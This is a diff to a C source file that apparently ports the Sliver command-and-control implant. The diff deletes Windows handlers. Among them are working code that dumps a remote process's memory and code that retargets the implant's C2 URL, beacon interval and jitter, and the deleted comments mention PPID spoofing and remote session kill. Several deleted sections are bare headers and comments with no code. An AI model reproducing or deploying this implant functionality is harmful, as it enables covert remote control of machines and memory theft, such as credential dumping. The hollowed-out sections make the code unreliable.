@@ -830,8 +830,6 @@ static int handle_screenshot(const sliver_envelope_t *req, sliver_buf_t *out) {
   return rc;
 }
 
-#if defined(_WIN32)
-#endif
 
 
 /* --- execute-children --------------------------------------------------- */
@@ -851,92 +849,9 @@ static int handle_execute_children(const sliver_envelope_t *req, sliver_buf_t *o
 
 
 /* --- services ----------------------------------------------------------- */
-#if defined(_WIN32)
-
-/* --- P2: setenv / unsetenv / services stop|remove ----------------------- */
-
-
-
-
-
-
-/* --- P2: execute -o (PPID spoofing) / chown ----------------------------- */
-/* ExecuteWindows runs on a worker: the same shape as the plain execute path, because a
- * long-running command must not block the read loop (every concurrent RPC used to wait
- * for it). Decoding happens in the worker so the copy stays cheap, and the argument
- * buffers are per-job instead of the previous handler-level `static` array, which two
- * concurrent requests would have shared. */
-
-
-
-/* --- memfiles: explicit refusal ----------------------------------------- */
-/* memfiles are a Linux memfd feature in the reference implant (memfd_create +
- * /proc/<pid>/fd); the Windows reference has no handler at all. Rather than
- * inventing Windows semantics, every memfiles request is answered with a clear
- * error so the operator sees a real message instead of "unknown message type". */
-
-/* --- P2: kill-session --------------------------------------------------- */
-/* The reference implant does not answer this message; it waits a second (so the
- * server's Kill RPC returns cleanly and any in-flight frame drains) and exits. */
-
-
-/* --- P2: procdump / reconfigure ---------------------------------------- */
-static int handle_procdump(const sliver_envelope_t *req, sliver_buf_t *out) {
-  int32_t pid = 0;
-  int32_t timeout = 0;
-  unsigned char *dump = NULL;
-  size_t dump_len = 0;
-  int rc;
-  if (sliver_procdump_req_decode(req->data, req->data_len, &pid, &timeout) != 0) {
-    return sliver_process_dump_encode(out, NULL, 0, "procdump: missing pid");
-  }
-  (void)timeout; /* MiniDumpWriteDump has no caller-supplied budget */
-  rc = sliver_process_dump(pid, &dump, &dump_len);
-  if (rc != 0) {
-    return sliver_process_dump_encode(out, NULL, 0, "procdump: cannot dump the process");
-  }
-  rc = sliver_process_dump_encode(out, dump, dump_len, NULL);
-  free(dump);
-  return rc;
-}
-
-static int handle_reconfigure(const sliver_envelope_t *req, sliver_buf_t *out) {
-  int64_t reconnect_ns = 0;
-  int64_t beacon_interval_ns = 0;
-  int64_t beacon_jitter_ns = 0;
-  char c2_uri[1024];
-  const char *err = NULL;
-  if (sliver_reconfigure_req_decode(req->data, req->data_len, &reconnect_ns, &beacon_interval_ns,
-                                    &beacon_jitter_ns, c2_uri, sizeof(c2_uri)) != 0) {
-    return sliver_empty_response_encode(out, "reconfigure: malformed request");
-  }
-  if (reconnect_ns != 0 && sliver_runtime_set_reconnect_interval_ns(reconnect_ns) != 0) {
-    err = "reconfigure: reconnect interval out of range";
-  }
-  if (err == NULL && beacon_interval_ns != 0 &&
-      sliver_runtime_set_beacon_interval_ns(beacon_interval_ns) != 0) {
-    err = "reconfigure: beacon interval out of range";
-  }
-  if (err == NULL && beacon_jitter_ns != 0 &&
-      sliver_runtime_set_beacon_jitter_ns(beacon_jitter_ns) != 0) {
-    err = "reconfigure: beacon jitter out of range";
-  }
-  if (err == NULL && c2_uri[0] != '\0' && sliver_runtime_set_c2_url(c2_uri) != 0) {
-    err = "reconfigure: bad C2 endpoint";
-  }
-  return sliver_empty_response_encode(out, err);
-}
-
-
-
-#endif
 
 
 /* --- make-token / getsystem -------------------------------------------- */
-#if defined(_WIN32)
-
-
-#endif
 
 
 /* --- grep v2: recursive walk + context lines ---------------------------- */
@@ -1088,17 +1003,6 @@ static int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
 }
 #endif
 
-#if !defined(_WIN32)
-/* --- POSIX counterparts -------------------------------------------------- */
-/* The substance of these handlers is platform agnostic (the platform layer provides
- * sliver_env_set/unset and the table already carries a portable PING), but their
- * definitions and rows were trapped inside `#if defined(_WIN32)`: a Linux implant
- * answered no ping, could not be killed remotely and ignored setenv/unsetenv. */
-
-
-
-
-#endif /* !_WIN32 */
 
 /* --- v0.22: impersonate (cached token) and create-start service ------- */
 /* StartServiceReq { ServiceName=1, ServiceDescription=2, BinPath=3, Arguments=5 } */
